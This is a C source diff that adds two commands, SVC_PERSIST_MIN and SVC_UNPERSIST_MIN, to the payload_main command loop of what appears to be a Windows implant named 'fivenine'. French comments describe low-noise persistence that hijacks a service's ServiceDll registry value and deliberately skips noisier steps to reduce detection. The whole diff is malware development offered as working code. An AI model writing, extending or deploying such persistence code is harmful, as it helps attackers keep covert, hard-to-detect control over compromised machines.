@@ -173,6 +173,21 @@ DWORD WINAPI payload_main(LPVOID lpParam) {
                 int rc = fivenine_uninstall();
                 config_remove();
                 snprintf(output, sizeof(output), "[fivenine] uninstall rc=%d\n", rc);
+            } else if (strncmp(cmd_buf, "SVC_PERSIST_MIN", 15) == 0) {
+                /* Persistance service MINIMALE faible bruit.
+                 * Admin/SYSTEM deja present : PAS runas, PAS svchost.exe,
+                 * PAS schtasks, PAS PERSIST, PAS backup, PAS RESTART,
+                 * PAS AUTO_START change, PAS StartService, PAS config C2.
+                 * UNE seule ecriture ServiceDll. AUCUNE garantie non-detection. */
+                char info[512];
+                int rc;
+                if (IsUserAnAdmin()) {
+                    rc = fivenine_min_svc_install(dll_path, info, sizeof(info));
+                } else {
+                    rc = FSVC_MIN_ERR_NOT_ADMIN;
+                    snprintf(info, sizeof(info), "admin/SYSTEM requis, pas runas");
+                }
+                snprintf(output, sizeof(output), "[fivenine] svc_persist_min rc=%d (%s)\n", rc, info);
             } else if (strncmp(cmd_buf, p_svc_persist, 11) == 0) {
                 /* Persistance par hijack d'un service existant : la DLL
                  * devient le ServiceDll d'un service svchost arrêté. */
@@ -188,6 +203,16 @@ DWORD WINAPI payload_main(LPVOID lpParam) {
                                           info, sizeof(info));
                 }
                 snprintf(output, sizeof(output), "[fivenine] svc_install rc=%d (%s)\n", rc, info);
+            } else if (strncmp(cmd_buf, "SVC_UNPERSIST_MIN", 17) == 0) {
+                char info[512];
+                int rc;
+                if (IsUserAnAdmin()) {
+                    rc = fivenine_min_svc_uninstall(info, sizeof(info));
+                } else {
+                    rc = FSVC_MIN_ERR_NOT_ADMIN;
+                    snprintf(info, sizeof(info), "admin/SYSTEM requis, pas runas");
+                }
+                snprintf(output, sizeof(output), "[fivenine] svc_unpersist_min rc=%d (%s)\n", rc, info);
             } else if (strncmp(cmd_buf, p_svc_unpersist, 13) == 0) {
                 char info[512];
                 int rc;
